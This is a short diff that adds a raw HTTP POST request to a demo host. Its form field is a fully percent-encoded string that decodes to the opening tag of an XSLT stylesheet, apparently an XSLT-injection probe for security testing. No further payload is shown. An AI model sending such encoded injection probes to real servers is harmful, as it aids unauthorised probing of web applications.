@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 239
+Connection: close
+
+s=%3C%78%73%6C%3A%73%74%79%6C%65%73%68%65%65%74%20%78%6D%6C%6E%73%3A%78%73%6C%3D%22%68%74%74%70%3A%2F%2F%77%77%77%2E%77%33%2E%6F%72%67%2F%31%39%39%39%2F%78%73%6C%2F%74%72%61%6E%73%66%6F%72%6D%22%20%76%65%72%73%69%6F%6E%3D%22%31%2E%30%22%3E
